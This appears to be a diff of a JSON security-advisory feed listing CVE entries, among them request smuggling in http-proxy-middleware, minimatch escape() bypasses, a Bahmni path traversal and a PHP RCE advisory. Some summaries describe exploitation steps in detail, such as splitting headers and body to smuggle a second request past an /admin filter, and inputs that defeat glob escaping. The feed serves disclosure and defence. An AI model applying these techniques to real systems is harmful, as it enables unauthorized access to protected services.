+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00449,
+      "epss_percentile": 0.40752,
       "stack_match": []
     },
     {
-      "id": "https://www.rapid7.com/blog/post/ve-cve-2026-125958-n-able-n-central-privilege-escalation-via-unsigned-upgrade-packages",
-      "title": "CVE-2026-125958: N-able N-central Privilege Escalation via Unsigned Upgrade Packages",
-      "summary": "Overview Earlier this year Rapid7 Intelligence conducted research into N-able N-central and developed an unauthenticated RCE exploitation chain that was disclosed to N-able in late August. The exploit chain consisted of three vulnerabilities that allowed a remote unauthenticated attacker to execute arbitrary code with root privileges on the underlying OS. N-able and Rapid7 disclosed the first two vulnerabilities in the chain, CVE-2026-86206 and CVE-2026-86207 , on September 8, 2026 in conjunction with the availability of vendor supplied updates to remediate the two issues. Today we are disclosing the third vulnerability in the chain, CVE-2026-125958 . CVE ID Description CWE CVSSv4 CVE-2026-125958 Unsigned NSP upgrade packages allow for arbitrary code execution as root CWE-494 7.5 (High) N-able has published an advisory for CVE-2026-125958, but has not confirmed if remediation is available or not. An unauthenticated attacker can chain CVE-2026-86206 and CVE-2026-86207 (Remediated via N-central 2026.3 Hotfix 3) with CVE-2026-125958 to achieve RCE with root privileges on an affected appliance. A proof-of-concept is now available to demonstrate the full chain against a vulnerable 2026.3.1.10 appliance, as shown below in Figure 1. Figure 1: Unauth RCE chaining CVE-2026-86206, CVE-2026-86207, and CVE-2026-125958. Product description N-able N-central is an enterprise-grade Remote Monitoring and Management (RMM) platform designed for Managed Service Providers (MSPs) and IT departments to monitor, manage, and secure complex, large-scale networks from a centralized dashboard. Credit This vulnerability was discovered by Stephen Fewer, Senior Principal Security Researcher at Rapid7 , and is being disclosed in accordance with Rapid7's vulnerability disclosure policy . Technical overview CVE-2026-125958 allows a remote attacker to go from an authenticated N-central administrator user to arbitrary code execution with root privileges on the underlying Operating System by leveraging",
-      "link": "https://www.rapid7.com/blog/post/ve-cve-2026-125958-n-able-n-central-privilege-escalation-via-unsigned-upgrade-packages",
-      "published": "2026-11-30T14:00:00+00:00",
-      "source": "Rapid7 Blog",
+      "id": "CVE-2026-140103",
+      "title": "http-proxy-middleware smuggles a second request when fixRequestBody runs before body arrival",
+      "summary": "### Summary\n\n`fixRequestBody` treats `req.readableLength === 0` as proof that a body parser consumed the request body. The same value is observed before any body byte has arrived. An unauthenticated client can therefore send the request headers first, wait one event-loop turn, and then send a body containing a complete second HTTP request.\n\nWhen a body-parser 1.x parser declined the declared media type, it has already assigned a truthy `req.body` but has not consumed the stream. `fixRequestBody` serializes that empty body, changes the upstream `Content-Length`, and writes it. `httpxy` subsequently pipes the still-live request stream into the same upstream request. The backend consumes the synthesized body at the declared length and parses the attacker's withheld bytes as a second request on the persistent connection.\n\nThat second request bypasses the gateway's route filter, explicit `/admin` denial, and trusted-header normalization. On the default 4.2.0 upstream pool, a following request can also receive the smuggled request's response. The PoC below uses no attacker credential: a public `/api/thing` request produces a backend `/admin/secret` request carrying the attacker-selected internal identity header, and an attacker-controlled follow-up receives `SECRET_ADMIN_ONLY`.\n\n### Details\n\nThe vulnerable guard is in [`src/handlers/fix-request-body.ts:30-39`](https://github.com/chimurai/http-proxy-middleware/blob/1c8255248e619ec01fd20e6eb1f660f7a1e38221/src/handlers/fix-request-body.ts#L30-L39):\n\n```ts\n// skip fixRequestBody() when req.readableLength not 0 (bodyParser failure)\nif (req.readableLength !== 0) {\n  return;\n}\n\nconst requestBody = req.body;\n\nif (!requestBody) {\n  return;\n}\n```\n\n`readableLength` reports bytes currently buffered in the readable queue. It is zero both after a parser drains the stream and before the client sends the body. The client controls which state applies by controlling body arrival.\n\nWith body-parser 1.20.3, [`json()` assigns `req.body = req",
+      "link": "https://github.com/advisories/GHSA-vp89-2qrg-8fwc",
+      "published": "2026-12-01T18:15:48Z",
+      "source": "GitHub Security Advisories",
       "tags": [
-        "research",
-        "metasploit"
+        "github",
+        "advisories",
+        "oss"
       ],
       "cve_ids": [
-        "CVE-2026-125958",
-        "CVE-2026-86206",
-        "CVE-2026-86207",
-        "CVE-2026-129271"
+        "CVE-2026-140103"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -875,8 +727,120 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.01254,
-      "epss_percentile": 0.69513,
+      "epss": 0.00513,
+      "epss_percentile": 0.45237,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-140006",
+      "title": "minimatch: minimatch.escape() output matches more or less than the literal input",
+      "summary": "### Summary\n\n`minimatch.escape()` is documented to \"Escape all magic characters in a glob pattern, so that it will only ever match literal strings.\" (README, section `minimatch.escape(pattern, options = {})`). In minimatch 11.0.5 (latest release; `main` is at the `v11.0.5` tag, commit `ea0a4a6`) four classes of input break that contract:\n\n1. A leading `!` is left unescaped. `escape('!secret.txt')` returns `'!secret.txt'`, which is a negated pattern. It matches every path except `secret.txt`, for example `passwd`. This holds in POSIX mode and in `windowsPathsNoEscape` mode.\n2. A leading `#` is left unescaped. `escape('#notes.md')` returns `'#notes.md'`, which is a comment pattern. It matches nothing, including `#notes.md`. This holds in both modes.\n3. An escaped backslash does not survive brace expansion. For the user text `x\\*` (x, backslash, star), `escape()` returns `x\\\\\\*`. Alone, that pattern matches only the literal. When the pattern also contains a brace group, brace-expansion turns `\\\\` back into a single `\\`, so the `*` becomes a live wildcard. The brace group can come from the caller (`escape(u) + '.{js,ts}'`) or, with default options, from the user text itself (`escape('x\\\\*{,}')`).\n4. With `{ windowsPathsNoEscape: true, magicalBraces: true }`, `escape('x{a,b}')` returns `x[{]a,b[}]`. Brace-expansion does not know `[...]` classes and expands it to `x[]a]` and `x[b[]`. The pattern matches `xa` and does not match `x{a,b}`.\n\nThe README documents negation and comments for patterns in general (README lines 484-493). The `escape()` section does not mention them, and its contract (\"only ever match literal strings\") is what callers rely on. The README warns that building a matcher from untrusted user patterns is unsafe. `escape()` is the documented way to make text match only as a literal (README.md:213-214), which is how callers embed untrusted text. These cases are inside that boundary. Behaviors 1 and 3 widen a match (fail open for an allowlist). Behavior 2 emp",
+      "link": "https://github.com/advisories/GHSA-c859-jr93-m5j4",
+      "published": "2026-12-01T18:06:47Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-140006"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00287,
+      "epss_percentile": 0.22798,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-63194",
+      "title": "Bahmni-Core: Path traversal enables arbitrary file write via admin CSV import",
+      "summary": "### Impact\nInsufficient validation of input paths during the admin CSV import process allows for potential arbitrary file write.\n\n### Patches\nPatches should be applied to bahmnicore-omod versions 0.93 and above.\n\n### Workarounds\n1. On the ingress-controller or proxy block/restrict access to /openmrs/ws/rest/v1/bahmnicore/admin/upload/* onto trusted IP addresses. \n2. Until application of the patched version, remove access to Bahmni frontend \"Admin Page\" and also review list of user access, although the backend API is still exposed. \n3. Audit Access: Review and restrict access to the Admin CSV import to only essential personnel. \n4. Monitor Logs: Closely monitor system and application logs for unusual activity, particularly around data-access and file-upload endpoints.",
+      "link": "https://github.com/advisories/GHSA-pmw7-2mfv-4592",
+      "published": "2026-12-01T17:30:00Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
+      ],
+      "cve_ids": [
+        "CVE-2026-63194"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.00488,
+      "epss_percentile": 0.43644,
+      "stack_match": []
+    },
+    {
+      "id": "https://thehackernews.com/2026/12/google-and-anthropic-ai-found-18-year.html",
+      "title": "Google and Anthropic AI Found an 18-Year-Old UEFI Flaw That Can Bypass Secure Boot",
+      "summary": "AI models at Google and Anthropic independently found a critical flaw in EDK II's network-boot code months before its October disclosure, the two companies said in accounts published last week and on Monday.\n\nThe 18-year-old bug, tracked as CVE-2026-97631, allows an attacker who can reach a machine over the network while it boots to run code on it before the operating system loads. In lab",
+      "link": "https://thehackernews.com/2026/12/google-and-anthropic-ai-found-18-year.html",
+      "published": "2026-12-01T16:31:45+00:00",
+      "source": "The Hacker News Security",
+      "tags": [
+        "news",
+        "zeroday"
+      ],
+      "cve_ids": [
+        "CVE-2026-97631"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.01418,
+      "epss_percentile": 0.73586,
+      "stack_match": []
+    },
+    {
+      "id": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-phpaftershell-nov-2026-kT9pL4Xe?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerability%20in%20PHP%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1",
+      "title": "Vulnerability in PHP Affecting Cisco Products: November 2026",
+      "summary": "On November 19, 2026, the PHP Foundation announced the availability of security fixes that address a critical vulnerability that could lead to remote code execution. This vulnerability is identified by CVE-2026-126714. For information about this vulnerability, see the advisory GHSA-fm2m-fjf5-v3cp . This vulnerability is being referenced as phpAfterShell . For information about Splunk products and offerings, see Vulnerabilities in PHP affecting Splunk Products - November 2026 . This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-phpaftershell-nov-2026-kT9pL4Xe Security Impact Rating: Critical CVE: CVE-2026-126714",
+      "link": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-phpaftershell-nov-2026-kT9pL4Xe?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerability%20in%20PHP%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1",
+      "published": "2026-12-01T16:11:16+00:00",
+      "source": "Cisco Security Advisories (PSIRT)",
+      "tags": [
+        "network",
+        "cisco",
+        "psirt",
+        "advisory"
+      ],
+      "cve_ids": [
+        "CVE-2026-126714"
+      ],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": false,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.316,
+      "epss_percentile": 0.98322,
       "stack_match": []
     }
   ]
